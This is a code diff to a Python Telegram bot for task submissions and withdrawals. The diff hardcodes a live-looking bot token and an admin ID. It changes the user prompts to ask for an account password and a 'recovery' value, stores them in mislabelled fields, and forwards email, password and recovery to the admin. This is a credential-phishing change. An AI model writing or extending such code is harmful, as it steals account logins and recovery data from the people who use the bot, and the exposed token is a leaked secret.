@@ -8,8 +8,9 @@ from telegram.error import BadRequest
 
 import db
 
-BOT_TOKEN = ""   # from @BotFather
-ADMIN_ID = 0     # your Telegram user ID
+BOT_TOKEN = "8728533717:AAEBua2R-7XtXe5ae85GrLAcVhAm-xds9c4"  #  # from @BotFather
+ADMIN_ID = 6601685044     # your Telegram user ID
+   # your Telegram user ID
 
 (TASK_ID, EMAIL, USERNAME, ID_NUMBER, REASON,
  ACC_NUMBER, BANK_NAME, ACC_NAME, WD_AMOUNT) = range(9)
@@ -62,12 +63,12 @@ async def task_id_received(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
 async def email_received(update: Update, context: ContextTypes.DEFAULT_TYPE):
     context.user_data["email"] = update.message.text.strip()
-    await _advance(update, context, "Please enter your username:")
+    await _advance(update, context, "Please enter your password:")
     return USERNAME
 
 async def username_received(update: Update, context: ContextTypes.DEFAULT_TYPE):
     context.user_data["username"] = update.message.text.strip()
-    await _advance(update, context, "Please enter your ID number:")
+    await _advance(update, context, "Please enter your recovery:")
     return ID_NUMBER
 
 async def id_number_received(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -82,8 +83,8 @@ async def id_number_received(update: Update, context: ContextTypes.DEFAULT_TYPE)
         f"Please confirm your details:\n\n"
         f"Task ID: {d['task_id']}\n"
         f"Email: {d['email']}\n"
-        f"Username: {d['username']}\n"
-        f"ID number: {d['id_number']}",
+        f"password: {d['username']}\n"
+        f"recovery: {d['id_number']}",
         reply_markup=keyboard
     )
     return ConversationHandler.END
@@ -108,8 +109,8 @@ async def sub_accept(update: Update, context: ContextTypes.DEFAULT_TYPE):
         f"New submission from {user.id} (@{user.username}):\n\n"
         f"Task ID: {d['task_id']}\n"
         f"Email: {d['email']}\n"
-        f"Username: {d['username']}\n"
-        f"ID number: {d['id_number']}\n\n"
+        f"password: {d['username']}\n"
+        f"recovery: {d['id_number']}\n\n"
         f"Submission ID: {submission_id}",
         reply_markup=admin_keyboard
     )
